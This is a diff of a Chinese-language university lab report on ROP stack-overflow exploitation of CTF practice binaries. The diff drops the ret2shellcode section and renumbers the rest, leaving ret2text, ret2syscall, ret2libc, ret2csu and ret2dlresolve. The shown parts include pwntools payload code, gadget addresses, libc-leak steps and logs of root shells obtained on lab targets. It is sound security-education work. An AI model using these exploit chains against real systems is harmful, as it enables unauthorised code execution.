@@ -2,7 +2,7 @@
 
 ## 1.1 实验目标
 
-本实验围绕 Linux x86 用户态栈溢出，复现并分析六种基本 ROP 利用方式（ret2text、ret2shellcode、ret2syscall、ret2libc1、ret2libc2、ret2libc3），以及 CTF-wiki 中的中级 ret2csu 与高级 ret2dlresolve。实验按统一流程开展：先确认二进制保护与漏洞位置，再查找可用的代码片段与内存区域，最后构造并验证完整利用链。
+本实验围绕 Linux x86 用户态栈溢出，复现并分析五种基本 ROP 利用方式（ret2text、ret2syscall、ret2libc1、ret2libc2、ret2libc3），以及 CTF-wiki 中的中级 ret2csu 与高级 ret2dlresolve。实验按统一流程开展：先确认二进制保护与漏洞位置，再查找可用的代码片段与内存区域，最后构造并验证完整利用链。
 
 具体目标如下：
 
@@ -23,7 +23,7 @@ ROP 利用通常需要满足两个条件：
 1. 存在可控制返回地址或控制流的漏洞（栈溢出、格式化字符串写、堆上函数指针覆盖等）。
 2. 程序或链接库中存在满足需求的 gadget，或可用的函数与系统调用入口。
 
-本实验的六个基础题目依次涵盖代码段已有 `system` 调用、存在可执行数据段、静态链接下直接发起系统调用、有 `system` 与 `/bin/sh`、缺少 `/bin/sh` 以及缺少 `system` 与 `/bin/sh` 需泄露 libc 地址等情形；中级 ret2csu 展示 64 位下通用初始化片段的参数控制；高级 ret2dlresolve 利用动态链接器的延迟绑定机制解析目标函数。
+本实验的五个基础题目依次涵盖代码段已有 `system` 调用、静态链接下直接发起系统调用、有 `system` 与 `/bin/sh`、缺少 `/bin/sh` 以及缺少 `system` 与 `/bin/sh` 需泄露 libc 地址等情形；中级 ret2csu 展示 64 位下通用初始化片段的参数控制；高级 ret2dlresolve 利用动态链接器的延迟绑定机制解析目标函数。
 
 ## 1.3 二进制保护机制
 
@@ -31,7 +31,7 @@ ROP 利用通常需要满足两个条件：
 
 | 保护 | 作用 | 对本实验的影响 |
 | --- | --- | --- |
-| NX / DEP | 数据页不可执行 | ret2shellcode 需要可执行的 `buf2`；其余题目用 ROP 绕过 |
+| NX / DEP | 数据页不可执行 | 所有靶场均开启 NX，采用 ROP 复用已有代码绕过 |
 | Stack Canary | 返回地址前插入 cookie，函数返回前校验 | 本题靶场均未开启；若开启需要先泄露/绕过 |
 | ASLR | 随机化栈、堆、mmap、libc 的基址 | ret2libc3、ret2csu 需要泄露 libc 地址；页内偏移不变 |
 | PIE | 随机化可执行文件基址 | 本题基本靶场均 No PIE，代码地址固定；PIE 下需先泄露基址 |
@@ -43,7 +43,6 @@ ROP 利用通常需要满足两个条件：
 | 题目 | 架构 | NX | PIE | RELRO | Canary | 保护特点 |
 | --- | --- | --- | --- | --- | --- | --- |
 | ret2text | i386 | 开 | 关 | Partial | 无 | 代码段可直接复用 |
-| ret2shellcode | i386 | 关/栈可执行 | 关 | Partial | 无 | 需要 RWX 数据段 |
 | ret2syscall | i386 | 开 | 关 | Partial | 无 | 静态链接，自带 gadget |
 | ret2libc1 | i386 | 开 | 关 | Partial | 无 | 有 system@plt 与 `/bin/sh` |
 | ret2libc2 | i386 | 开 | 关 | Partial | 无 | 缺 `/bin/sh`，但有 gets |
@@ -55,22 +54,21 @@ ROP 利用通常需要满足两个条件：
 
 课程要求复现课堂讲授的 4~5 种基本 ROP 利用，并从中高级 ROP 中任选一题撰写 4 页以上分析。本实验完成了以下内容：
 
-- 复现全部六种基本 ROP 利用。
+- 复现五种基本 ROP 利用（ret2text、ret2syscall、ret2libc1、ret2libc2、ret2libc3）。
 - 同时完成中级 ret2csu 与高级 ret2dlresolve，两节正文均达 4 页。
 - 涵盖 32 位与 64 位、静态链接与动态链接、No PIE 与 ASLR 泄露、Partial RELRO 等多种配置。
-- 通过 `tools/run_all.py` 自动重跑全部利用脚本，归档 `evidence/verify.json` 与逐题运行日志。
-- 记录实验过程中遇到的调试问题与环境差异（如 ret2shellcode 的 RW/RWX 差异）。
+- 通过 `tools/run_all.py` 自动重跑利用脚本，归档 `evidence/verify.json` 与逐题运行日志。
+- 记录实验过程中遇到的调试问题与环境差异（如 Apple Silicon 上的 gdb 调试与动态链接版本表检查）。
 
 | 编号 | 案例 | 对应课件页码 | 本报告章节 |
 | --- | --- | --- | --- |
 | 1 | ret2text | 17–25 | 第 4 节 |
-| 2 | ret2shellcode | 26–30 | 第 5 节 |
-| 3 | ret2syscall | 31–38 | 第 6 节 |
-| 4 | ret2libc1 | 39–48 | 第 7 节 |
-| 5 | ret2libc2 | 49–58 | 第 8 节 |
-| 6 | ret2libc3 | 59–71 | 第 9 节 |
-| 7 | 中级 ret2csu | CTF-wiki medium-rop | 第 10 节 |
-| 8 | 高级 ret2dlresolve | CTF-wiki advanced-rop | 第 11 节 |
+| 2 | ret2syscall | 31–38 | 第 5 节 |
+| 3 | ret2libc1 | 39–48 | 第 6 节 |
+| 4 | ret2libc2 | 49–58 | 第 7 节 |
+| 5 | ret2libc3 | 59–71 | 第 8 节 |
+| 6 | 中级 ret2csu | CTF-wiki medium-rop | 第 9 节 |
+| 7 | 高级 ret2dlresolve | CTF-wiki advanced-rop | 第 10 节 |
 
 ## 1.5 报告与证据的组织
 
@@ -83,9 +81,9 @@ ROP 利用通常需要满足两个条件：
 | `evidence/checksec/` | 每个靶场的保护矩阵 |
 | `evidence/disasm/` | ELF 头/段/节/动态信息、反汇编、gadget 搜索 |
 | `evidence/gdb/` | qemu gdbstub 下的寄存器与栈记录 |
-| `evidence/runs/` | 8 个 exploit 的 AUTO 模式完整日志 |
+| `evidence/runs/` | 各题 exploit 的 AUTO 模式完整日志 |
 | `evidence/verify.json` | 自动化验证汇总（环境、逐题 returncode、标记） |
-| `evidence/hashes.txt` | 靶场、补丁版、exploit 的 SHA-256 |
+| `evidence/hashes.txt` | 靶场与 exploit 的 SHA-256 |
 
 # 2 实验环境与可复现性
 
@@ -133,7 +131,6 @@ RUN python3 -m pip install --no-cache-dir pwntools==4.15.1 ROPgadget==7.7
 | 文件 | SHA-256（前 16 位） | 说明 |
 | --- | --- | --- |
 | `ret2text` | `edf54bc12bb24c98` | 课堂 ret2text 例题 |
-| `ret2shellcode` | `ef0b9645c0c5609d` | 原始数据段为 RW |
 | `ret2syscall` | `d0886c2165237b99` | 静态链接 |
 | `ret2libc1` | `c5603c89e49279a6` | Partial RELRO |
 | `ret2libc2` | `dbad0d8698945060` | 无 `/bin/sh` |
@@ -141,31 +138,7 @@ RUN python3 -m pip install --no-cache-dir pwntools==4.15.1 ROPgadget==7.7
 | `level5` | `16c4c3a872b2cf50` | 中级 ret2csu，x86-64 |
 | `main.c` | `7c5ae6c7f8764e76` | ret2dlresolve 源码 |
 
-## 2.4 ret2shellcode 的数据段差异
-
-`ret2shellcode` 将 `gets` 读入的内容复制到 `.bss` 段的 `buf2`（`0x0804a080`）。课件和 CTF-wiki 教程假设 `buf2` 所在页具有可执行权限，对应的 payload 由 shellcode、填充字节与 `p32(buf2)` 组成。当前 ctf-challenges 仓库中的二进制文件，其第二个 `PT_LOAD` 段权限为 `rw-`：
-
-```text
-LOAD off 0x00000f08 vaddr 0x08049f08 ... flags rw-
-```
-
-在 Ubuntu 20.04 容器中直接按课件 payload 运行，跳转至 `buf2` 取指时会触发 `SIGSEGV`，原因在于当前靶场二进制与课件环境在段权限上存在差异。为了在不改变代码、数据、符号与地址的前提下复现课堂场景，编写了 `tools/patch_rwx.py`：
-
-```bash
-python3 tools/patch_rwx.py targets/ret2shellcode targets/ret2shellcode_rwx \
-    --contains 0x804a080
-```
-
-脚本只解析 ELF program header，把覆盖 `0x804a080` 的 `PT_LOAD` 的 `p_flags` 从 `0x6`（RW）改为 `0x7`（RWE），然后重新计算哈希。补丁前后：
-
-| 文件 | PT_LOAD flags | SHA-256（前 16 位） |
-| --- | --- | --- |
-| `ret2shellcode` | `RW` | `ef0b9645c0c5609d` |
-| `ret2shellcode_rwx` | `RWE` | `2815c4e76c071578` |
-
-第 5 节记录了原版运行失败、打补丁以及补丁版运行成功的完整对照过程。
-
-## 2.5 ret2dlresolve 靶场的编译
+## 2.4 ret2dlresolve 靶场的编译
 
 `main.c` 来自 2015-XDCTF-pwn200。`targets/Makefile` 用固定参数编译：
 
@@ -188,7 +161,7 @@ gcc -fno-stack-protector -fcf-protection=none -m32 -z relro -z lazy -no-pie \
 | `.bss` | `0x0804c028` | 可写的伪造区 |
 | `write@got` | `0x0804c01c` | 伪造重定位的 `r_offset` |
 
-## 2.6 Apple Silicon 平台上的 gdb 调试
+## 2.5 Apple Silicon 平台上的 gdb 调试
 
 本实验的容器运行在 Apple Silicon 宿主机上。Docker Desktop 的 `linux/amd64` 用户态模拟不支持 `ptrace`，直接在容器内运行 `gdb ./ret2text` 会报错：
 
@@ -217,7 +190,7 @@ esp            0xffffece0          0xffffece0
 
 ![图 1　实验环境与调试链路：macOS → Docker → qemu gdbstub → gdb](figures/fig08_environment.png)
 
-## 2.7 复现与验证命令
+## 2.6 复现与验证命令
 
 在容器内、源码根目录执行：
 
@@ -232,9 +205,9 @@ make -C targets main_partial_relro_32
 python3 tools/run_all.py
 ```
 
-`collect_evidence.sh` 会调用 `run_all.py`，最终生成 `evidence/verify.json`。其中 `all_passed` 为 `true` 表示八个案例全部通过。每题的完整输出在 `evidence/runs/<name>.log`，报告第 4–11 节引用了其中的关键片段。
+`collect_evidence.sh` 会调用 `run_all.py`，最终生成 `evidence/verify.json`。其中 `all_passed` 为 `true` 表示所有案例均已通过。每题的完整输出在 `evidence/runs/<name>.log`，报告第 4–10 节引用了其中的关键片段。
 
-## 2.8 Git 仓库
+## 2.7 Git 仓库
 
 本实验的源码仓库地址如下：
 
@@ -323,7 +296,7 @@ ROPgadget --binary targets/ret2syscall --string '/bin/sh'
 
 | 保护 | 直接后果 | 本实验的应对 |
 | --- | --- | --- |
-| NX | 栈/堆 shellcode 不可执行 | ret2text/ret2libc/ret2syscall；ret2shellcode 依赖 RWX 数据段 |
+| NX | 栈/堆 shellcode 不可执行 | ret2text、ret2syscall、ret2libc、ret2csu、ret2dlresolve 均通过代码复用绕过 |
 | ASLR | libc、栈、mmap 基址随机 | ret2libc3、ret2csu 泄露 libc 地址；No PIE 题不用管代码基址 |
 | PIE | 代码基址随机 | 本题 No PIE；若开启需先泄露代码地址 |
 | Partial RELRO | GOT 可写 | ret2libc3 的泄露、ret2dlresolve 的伪造重定位 |
@@ -397,78 +370,15 @@ qemu: uncaught target signal 11 (Segmentation fault) - core dumped
 
 ret2text 只需覆写返回地址为程序代码段中已有的目标指令地址，无需搜索 gadget 或泄露 libc。实际程序中较少直接包含可执行 shell 的函数片段，本题主要用于演示通过覆盖返回地址劫持控制流的基本原理。课件第 19 页提到访存对齐要求，构造 payload 时需保证 4 字节对齐与小端序打包，本实验使用 `flat` 和 `p32` 处理。
 
-# 5 ret2shellcode
+# 5 ret2syscall
 
 ## 5.1 题目与保护
-
-ret2shellcode 的目标是执行自己写入的 shellcode。靶场 `ret2shellcode` 是 32 位、No PIE，`main` 中 `gets(buf)` 后执行 `strncpy(buf2, buf, 100)`，把输入复制到 `.bss` 的 `buf2`（`0x0804a080`）。程序本身没有 `system`，但 `buf2` 所在页在课堂环境中是可读、可写、可执行的。
-
-`checksec` 显示 `NX disabled`、`Stack: Executable`、`RWX: Has RWX segments`。这里的 `RWX` 需要结合 program header 看：原始二进制的数据段是 RW，GNU_STACK 是 RWE；真正决定 `buf2` 能否执行的是覆盖 `0x0804a080` 的 `PT_LOAD` 的 `p_flags`。
-
-## 5.2 数据段权限：从 RW 到 RWE
-
-第 2.4 节已经说明：当前 ctf-challenges 仓库的二进制，其数据段 `PT_LOAD` 是 `rw-`。原版运行时的内存映射（容器内 `/proc/<pid>/maps`）：
-
-```text
-08048000-08049000 r--p  ... /lab/targets/ret2shellcode
-08049000-0804a000 r--p  ... /lab/targets/ret2shellcode
-0804a000-0804b000 rw-p  ... /lab/targets/ret2shellcode
-```
-
-`0x0804a080` 落在 `rw-p` 页，返回过去取指会失败。课堂幻灯片第 27 页的 `checksec` 显示 `RWX: Has RWX segments`，说明课堂使用的二进制在该段上带 `PF_X`。为了复现课堂场景，本实验用 `tools/patch_rwx.py` 只改 `p_flags`：
-
-```text
-[*] PT_LOAD[3]: vaddr=0x8049f08 filesz=0x128 memsz=0x1dc flags=0x6 (RW-)
-[*] p_flags: 0x6 -> 0x7 (RWE)
-[*] 输入 SHA-256: ef0b9645c0c5609d88865f831bf2deeb3ab96348ef48fe369f14c8725b17152d
-[*] 输出 SHA-256: 2815c4e76c071578e1b1bcabca7e5085895addfcc8beb00c20a0eed247359560
-```
-
-补丁不改变代码、数据、符号和任何地址；`buf2` 仍然是 `0x0804a080`。报告保留原版失败记录：直接对 `ret2shellcode` 发送同样的 payload，返回 `buf2` 时会 `SIGSEGV`；对 `ret2shellcode_rwx` 发送则成功。
-
-## 5.3 payload 与利用
-
-payload 是 shellcode + 填充到 112 字节 + `p32(buf2)`。`gets` 读入后，`strncpy(buf2, buf, 100)` 只复制前 100 字节，因此 shellcode 必须放在前 100 字节内；本实验用 `shellcraft.sh()` 生成 44 字节 shellcode，远小于 100。
-
-![图 5　ret2shellcode：shellcode 写入 buf2，返回地址指向 buf2](figures/fig03_ret2shellcode.png)
-
-核心代码：
-
-```python
-OFFSET = 112
-BUF2 = 0x804A080
-shellcode = asm(shellcraft.sh())
-payload = flat([shellcode.ljust(OFFSET, b"A"), p32(BUF2)])
-```
-
-`basic/ret2shellcode/exploit.py` 在执行前会检查目标 ELF 中覆盖 `buf2` 的 `PT_LOAD` 是否带 `PF_X`；若误用原版二进制，脚本会报错并提示 `patch_rwx.py` 命令。
-
-## 5.4 运行结果
-
-```text
-[*] buf2 所在 PT_LOAD p_flags=0x7（含 PF_X，RWX 已就绪）
-[*] shellcode 长度 = 44
-[*] buf2 = 0x804a080, 覆盖偏移 = 112
-...
-bye bye ~uid=0(root) gid=0(root) groups=0(root)
-PWNED_ret2shellcode
-```
-
-## 5.5 讨论
-
-ret2shellcode 依赖两个条件同时成立：程序存在可写且可执行的内存区域，且存在能将输入数据写入固定地址的函数（本题为 `strncpy` 写入 `.bss` 的 `buf2`）。现代操作系统与编译配置通常开启 NX 且不提供固定地址的 RWX 数据段，该题主要用于演示代码注入型利用的基本过程。
-
-此外，shellcode 内容与目标架构直接相关。本实验使用 pwntools 生成 i386 平台的 44 字节机器码，若手动编写需避开 `\x00` 字节，防止被 `gets` 或 `strncpy` 截断；更换架构或实现方式后长度也会变化。
-
-# 6 ret2syscall
-
-## 6.1 题目与保护
 
 ret2syscall 的目标是在没有 `system`、也没有可执行数据段的情况下，直接发起 `execve("/bin/sh", NULL, NULL)` 系统调用。靶场 `ret2syscall` 是 32 位静态链接的 bamboofox `rop`，仅开启 NX，No PIE。静态链接意味着二进制里带有大量 libc/启动代码，gadget 非常丰富。
 
 `checksec`：`NX enabled`、`No PIE`、`Static`（`file` 显示 statically linked）。
 
-## 6.2 系统调用约定
+## 5.2 系统调用约定
 
 i386 Linux 的系统调用通过 `int 0x80` 进入内核，调用号放在 `eax`，参数依次放在 `ebx`、`ecx`、`edx`、`esi`、`edi`、`ebp`。`execve` 的调用号是 `0xb`，参数是：
 
@@ -478,7 +388,7 @@ i386 Linux 的系统调用通过 `int 0x80` 进入内核，调用号放在 `eax`
 
 因此需要三个原语：设置 `eax=0xb`、设置 `ebx/ecx/edx`、执行 `int 0x80`。
 
-## 6.3 gadget 搜索
+## 5.3 gadget 搜索
 
 ```text
 0x080bb196 : pop eax ; ret
@@ -491,9 +401,9 @@ i386 Linux 的系统调用通过 `int 0x80` 进入内核，调用号放在 `eax`
 
 `/bin/sh` 字符串来自源码里的全局变量 `char *shell = "/bin/sh";`，静态链接后落在数据段，地址固定。`int 0x80` 在静态 libc 的代码段中，地址固定。
 
-## 6.4 payload
+## 5.4 payload
 
-![图 6　ret2syscall：用 gadget 设置寄存器后执行 int 0x80](figures/fig04_ret2syscall.png)
+![图 5　ret2syscall：用 gadget 设置寄存器后执行 int 0x80](figures/fig04_ret2syscall.png)
 
 payload：
 
@@ -515,7 +425,7 @@ payload = flat([
 ])
 ```
 
-## 6.5 运行结果
+## 5.5 运行结果
 
 ```text
 [*] /bin/sh = 0x80be408
@@ -529,24 +439,24 @@ PWNED_ret2syscall
 
 进程退出码为 0，说明 `execve` 成功替换了进程映像，没有出现额外的段错误。这与 ret2text/ret2libc 的 `system` 路径不同：`execve` 不 fork 子进程，直接替换当前进程，因此 shell 退出后进程也就结束。
 
-## 6.6 讨论
+## 5.6 讨论
 
 在静态链接二进制中构造 ret2syscall 利用链时，需要找到能够设置各系统调用寄存器的 gadget 组合，具体需注意以下几点：
 
 - 栈上参数的顺序必须与 gadget 中 `pop` 指令的执行顺序一致。
 - gadget 地址中不能包含 `\x00`，否则会被 `gets` 截断；本题所选地址均不含零字节。
 - 本题未开启 PIE，gadget 地址固定；若开启 PIE，需先泄露代码段基址。
-- 若二进制中不含目标字符串，可先调用输入函数将其写入 `.bss` 段（见第 8 节 ret2libc2）。
+- 若二进制中不含目标字符串，可先调用输入函数将其写入 `.bss` 段（见第 7 节 ret2libc2）。
 
-# 7 ret2libc1
+# 6 ret2libc1
 
-## 7.1 题目与保护
+## 6.1 题目与保护
 
 ret2libc1 的目标是调用 libc 中的 `system("/bin/sh")`。靶场 `ret2libc1` 是 32 位、No PIE、仅开启 NX 的 bamboofox 例题。`main` 中有 `gets(buf)` 栈溢出，`secure()` 中调用了 `system("shell!?")`（参数不对），但 `.rodata` 中存在 `/bin/sh` 字符串（`0x08048720`），同时存在 `system@plt`（`0x08048460`）。
 
 `checksec`：`NX enabled`、`No PIE`、`Partial RELRO`、`No canary`。
 
-## 7.2 system 的栈帧
+## 6.2 system 的栈帧
 
 `system` 按 cdecl 调用约定从 `[esp+4]` 读取第一个参数，从 `[esp]` 读取返回地址。只要进入 `system@plt` 时栈布局符合该约定，函数即可正常执行。对应的 payload 布局为：
 
@@ -556,9 +466,9 @@ ret2libc1 的目标是调用 libc 中的 `system("/bin/sh")`。靶场 `ret2libc1
 
 执行过程：`main` 的 `ret` 弹出 `system@plt`，`esp` 指向假返回地址；`system` 进入后按 cdecl 把假返回地址当作返回地址、把 `/bin/sh` 当作第一个参数，调用 `execve`/`/bin/sh`。假返回地址可以是任意 4 字节（本实验用 `0xdeadbeef`），因为 shell 退出后程序已经不需要正常返回。
 
-## 7.3 payload 与运行
+## 6.3 payload 与运行
 
-![图 7　ret2libc1/2/3 的 payload 对照](figures/fig05_ret2libc.png)
+![图 6　ret2libc1/2/3 的 payload 对照](figures/fig05_ret2libc.png)
 
 ```python
 payload = flat([
@@ -578,19 +488,19 @@ uid=0(root) gid=0(root) groups=0(root)
 PWNED_ret2libc1
 ```
 
-## 7.4 讨论
+## 6.4 讨论
 
 ret2libc1 靶场同时包含 `system@plt` 和 `/bin/sh` 字符串，重点在于按照 cdecl 调用约定排布 `system` 的返回地址与参数槽位。课件第 44 页指出 IA-32 通过栈传递参数，参数位于 `[esp+4]`，该栈帧布局在 ret2libc2 与 ret2libc3 中同样适用。
 
-# 8 ret2libc2
+# 7 ret2libc2
 
-## 8.1 题目与保护
+## 7.1 题目与保护
 
 ret2libc2 把二进制中的 `/bin/sh` 字符串删掉了，但仍保留 `gets@plt` 和 `system@plt`。目标是先用 `gets` 把 `/bin/sh` 写到可写的 bss（`buf2 = 0x0804a080`），再用 `system(buf2)` 执行。
 
 `checksec`：`NX enabled`、`No PIE`、`Partial RELRO`、`No canary`。
 
-## 8.2 栈平衡
+## 7.2 栈平衡
 
 如果直接写：
 
@@ -608,7 +518,7 @@ ret2libc2 把二进制中的 `/bin/sh` 字符串删掉了，但仍保留 `gets@p
 [system@plt] [0xdeadbeef] [buf2]
 ```
 
-## 8.3 payload 与运行
+## 7.3 payload 与运行
 
 ```python
 pop_ebx = 0x804843D
@@ -631,19 +541,19 @@ uid=0(root) gid=0(root) groups=0(root)
 PWNED_ret2libc2
 ```
 
-## 8.4 讨论
+## 7.4 讨论
 
 ret2libc2 先通过已有输入函数向可写内存写入参数字符串，再调用目标函数，不依赖二进制中预先存在的字符串。需要注意 `gets` 读到换行符才返回，因此第二次输入需单独成行；若将参数与后续命令合并为一行，`gets` 会将整行内容写入 `buf2`。本实验在 AUTO 模式下先单独发送字符串，待子进程接管标准输入后再发送验证命令。
 
-# 9 ret2libc3
+# 8 ret2libc3
 
-## 9.1 题目与保护
+## 8.1 题目与保护
 
 ret2libc3 把 `system` 和 `/bin/sh` 都删掉了，只留下 `gets`。要获得 shell，必须先泄露 libc 地址，再计算 `system` 与 `/bin/sh` 的运行时地址。靶场是 32 位、No PIE、Partial RELRO、NX，ASLR 开启。
 
 `checksec`：`NX enabled`、`No PIE`、`Partial RELRO`、`No canary`。
 
-## 9.2 泄露 __libc_start_main
+## 8.2 泄露 __libc_start_main
 
 `__libc_start_main` 是程序启动时由 libc 调用的函数，它的 GOT 表项在程序运行后已经被解析为 libc 中的真实地址。`puts` 可以输出这个地址：
 
@@ -661,7 +571,7 @@ p.recvuntil(b"Can you find it !?")   # 等 _start 重跑 main
 p.sendline(stage2)
 ```
 
-## 9.3 libc 基址与偏移
+## 8.3 libc 基址与偏移
 
 libc 的 ASLR 只随机化基址，页内偏移固定。已知 `__libc_start_main` 在 libc 中的偏移为 `0x1ade0`，则：
 
@@ -682,7 +592,7 @@ system    = libc_base + 0x41780
 
 `/proc/<pid>/maps` 的 libc 起始地址与计算出的 `0x40838000` 一致，验证了泄露值与偏移计算的正确性。在 qemu-user 模拟环境下，32 位 libc 的映射地址位于 `0x408xxxxx` 附近（原生 Linux 通常位于 `0xf7xxxxxx`），地址空间排布不同，但基址加偏移的计算方式一致。
 
-## 9.4 第二次劫持
+## 8.4 第二次劫持
 
 第二次溢出只需要：
 
@@ -697,15 +607,15 @@ uid=0(root) gid=0(root) groups=0(root)
 PWNED_ret2libc3
 ```
 
-## 9.5 libc 版本匹配与工具
+## 8.5 libc 版本匹配与工具
 
 ret2libc3 的地址计算依赖目标运行环境的 libc 版本。本实验使用容器内的 glibc 2.31，与课件第 45 页的 `libc6-i386 v2.31` 保持一致。若缺少靶机 libc 文件，可借助 libc-database、LibcSearcher 等工具根据符号名与低 12 位页内偏移进行匹配，其命中率取决于数据库覆盖度。本实验直接使用容器内对应的 libc 文件计算偏移。
 
 此外，`puts` 的输出以 `\x00` 结尾，直接调用 `recvline` 容易将后续提示一并读入，仅调用 `recv(4)` 则可能将多余字节残留在输入缓冲区中影响第二次写入时序。本实验通过 `recv(4)` 读取地址并结合 `recvuntil` 等待第二次提示字符串来保持交互同步。
 
-# 10 中级 ROP：ret2csu
+# 9 中级 ROP：ret2csu
 
-## 10.1 题目与保护
+## 9.1 题目与保护
 
 中级部分选择 CTF-wiki medium-rop 中的 ret2csu，靶场是 hitcon level5。它是 64 位、No PIE、仅开启 NX 的 ELF，`vulnerable_function` 中有一个明显的栈溢出：
 
@@ -728,7 +638,7 @@ ret2libc3 的地址计算依赖目标运行环境的 libc 版本。本实验使�
 
 `checksec`：`amd64-64-little`、`NX enabled`、`No PIE (0x400000)`、`Partial RELRO`、`No canary`。
 
-## 10.2 为什么需要 ret2csu
+## 9.2 为什么需要 ret2csu
 
 64 位 System V 调用约定用寄存器传参：`rdi`、`rsi`、`rdx`、`rcx`、`r8`、`r9`。如果程序里没有足够的 `pop rdi; ret`、`pop rsi; ret`、`pop rdx; ret`，就很难直接调用 `write(1, got, 8)` 这样的函数。`__libc_csu_init` 是 GCC 为 C 程序生成的初始化函数，几乎每个动态链接的 x86-64 程序都有；它的尾部可以弹出 6 个寄存器，中部可以把 `r13/r14/r15d` 放进 `rdx/rsi/rdi`，并间接调用 `[r12+rbx*8]`。这就是 ret2csu 的通用性来源。
 
@@ -754,7 +664,7 @@ ret2libc3 的地址计算依赖目标运行环境的 libc 版本。本实验使�
 
 若设置 `rbx=0`、`rbp=1`，`add rbx, 0x1` 后 `rbx == rbp`，跳过 `jne` 循环，随后执行 `add rsp, 0x8`（与函数序言中的 `sub rsp, 0x8` 配对）以及 6 条 `pop` 指令，最后通过 `ret` 跳转到下一个目标地址。
 
-## 10.3 三阶段利用
+## 9.3 三阶段利用
 
 目标是 `execve("/bin/sh", NULL, NULL)`，但程序里没有 `execve` 的 PLT，也没有 `/bin/sh`。分三步：
 
@@ -764,7 +674,7 @@ ret2libc3 的地址计算依赖目标运行环境的 libc 版本。本实验使�
 
 每一步都返回 `main`，重新触发 `read`，所以可以分三次发送 payload。
 
-![图 8　ret2csu：csu gadget 与三阶段利用](figures/fig06_ret2csu.png)
+![图 7　ret2csu：csu gadget 与三阶段利用](figures/fig06_ret2csu.png)
 
 `csu` 辅助函数：
 
@@ -794,7 +704,7 @@ payload += b"B" * 0x38 + p64(last)
 
 第 3 阶段调用的是 `[bss]`，即第 2 阶段写入的 `execve` 地址；参数 `rdi=bss+8` 指向 `/bin/sh`。
 
-## 10.4 运行结果
+## 9.4 运行结果
 
 ```text
 [*] write@got = 0x601018, read@got = 0x601020, bss = 0x601040
@@ -809,13 +719,13 @@ uid=0(root) gid=0(root) groups=0(root)
 PWNED_ret2csu
 ```
 
-## 10.5 讨论与改进
+## 9.5 讨论与改进
 
 ret2csu 的优点是通用：只要程序包含 `__libc_csu_init`，即可在缺少 `pop rdi/rsi/rdx` 片段的情况下控制前三个参数。缺点是 payload 较长（每阶段约 `0x100` 字节），当可读入长度受限时需提前控制 `rbx`/`rbp` 或拆分阶段。CTF-wiki 的 medium-rop 页面讨论了提前控制 `rbx`/`rbp` 与多次复用等优化方式；本题 `read` 允许读入 `0x200` 字节，因此采用直接的三阶段构造。
 
 另一个细节是 libc 版本。靶场目录中附带了 2.23 版本的 `libc.so.6`，容器实际加载的是 2.31 版本。本实验通过泄露 `write` 地址并结合容器内本机 libc 偏移计算 `execve` 地址，只要运行环境与 `LIBC` 指向的库文件一致即可工作。报告中的 `leaked write` 与 `libc base` 为一次实际运行的输出，ASLR 会改变运行时基址，但 `write` 与 `execve` 之间的偏移固定。
 
-## 10.6 栈布局的算术与调试要点
+## 9.6 栈布局的算术与调试要点
 
 `csu` payload 的每一段都有明确用途，长度可以逐段相加：
 
@@ -841,13 +751,13 @@ ret2csu 的优点是通用：只要程序包含 `__libc_csu_init`，即可在缺
 
 `mov edi, r15d` 会将 `rdi` 的高 32 位清零，由于 No PIE 下 `bss+8`（`0x601048`）位于低 32 位地址空间，截断后仍为完整地址。`rbp=1` 使 `cmp rbx, rbp` 在 `rbx` 从 0 增至 1 后相等从而退出循环，避免继续间接调用非法地址。
 
-## 10.7 与 ret2libc 的对照
+## 9.7 与 ret2libc 的对照
 
 ret2libc1/2/3 位于 32 位架构，按栈传递参数，只需排布 `[esp]` 与 `[esp+4]`；ret2csu 位于 64 位架构，按寄存器传递参数，需要控制 `rdi`、`rsi`、`rdx`。由于靶场缺少单独的 `pop rdi/rsi/rdx; ret` 短片段，本实验借助编译器在 `__libc_csu_init` 中生成的通用指令序列完成多寄存器赋值；若目标二进制中不包含该函数，则需改用短 gadget 组合、ret2dlresolve 或 SROP 等方式。
 
-# 11 高级 ROP：ret2dlresolve
+# 10 高级 ROP：ret2dlresolve
 
-## 11.1 题目与目标
+## 10.1 题目与目标
 
 高级部分选择 CTF-wiki advanced-rop 中的 ret2dlresolve，靶场是 2015-XDCTF-pwn200（`main.c`）。它是 32 位、No PIE、Partial RELRO、NX，`vuln` 中 `read(0, buf, 0x100)` 存在栈溢出，缓冲区在 `ebp-0x6c`，返回地址偏移 112。
 
@@ -855,7 +765,7 @@ ret2libc1/2/3 位于 32 位架构，按栈传递参数，只需排布 `[esp]` �
 
 `checksec`：`i386-32-little`、`NX enabled`、`No PIE`、`Partial RELRO`、`No canary`。
 
-## 11.2 动态链接器的解析过程
+## 10.2 动态链接器的解析过程
 
 第一次调用某个 libc 函数时，对应的 GOT 表项尚未解析，仍指向 PLT 桩中的延迟绑定指令：
 
@@ -882,11 +792,11 @@ jmp plt0
 
 在 Partial RELRO 配置下，`.dynamic` 为只读，无法直接修改 `DT_STRTAB`；由于 `_dl_runtime_resolve` 未校验 `reloc_index` 是否落在 `.rel.plt` 内以及符号下标是否落在 `.dynsym` 内，可将 `reloc_index` 指向 `.bss` 中构造的 `Elf32_Rel`，令 `r_info` 指向 `.bss` 中构造的 `Elf32_Sym`，并使 `st_name` 指向构造的符号名字符串 `"system"`，从而由动态链接器按正常流程完成符号解析。
 
-## 11.3 伪造布局
+## 10.3 伪造布局
 
 本实验的 bss 伪造区从 `base = 0x0804c828` 开始，布局如下：
 
-![图 9　ret2dlresolve：在 bss 伪造重定位项、符号和字符串](figures/fig07_ret2dlresolve.png)
+![图 8　ret2dlresolve：在 bss 伪造重定位项、符号和字符串](figures/fig07_ret2dlresolve.png)
 
 | 偏移 | 内容 | 作用 |
 | --- | --- | --- |
@@ -915,7 +825,7 @@ stage1 = b"A" * 112 + rop.chain()
 
 `_dl_runtime_resolve` 解析出 `system` 后，把它写回 `write@got`，然后跳到 `system`；此时栈上的 `[esp]` 是 `0xdeadbeef`，`[esp+4]` 是 `binsh`，正好符合 `system(binsh)` 的 cdecl 布局。
 
-## 11.4 符号版本表检查与布局搜索
+## 10.4 符号版本表检查与布局搜索
 
 glibc 的 `_dl_fixup` 在解析符号时会检查版本表：
 
@@ -949,7 +859,7 @@ if (l->l_info[VERSYMIDX(DT_VERSYM)] != NULL) {
 
 动态搜索能适应不同编译结果下 `.gnu.version` 的地址变化，脚本可自动定位满足条件的 `base`。
 
-## 11.5 运行结果
+## 10.5 运行结果
 
 ```text
 [*] Loading gadgets for '/lab/targets/main_partial_relro_32'
@@ -960,7 +870,7 @@ PWNED_ret2dlresolve
 
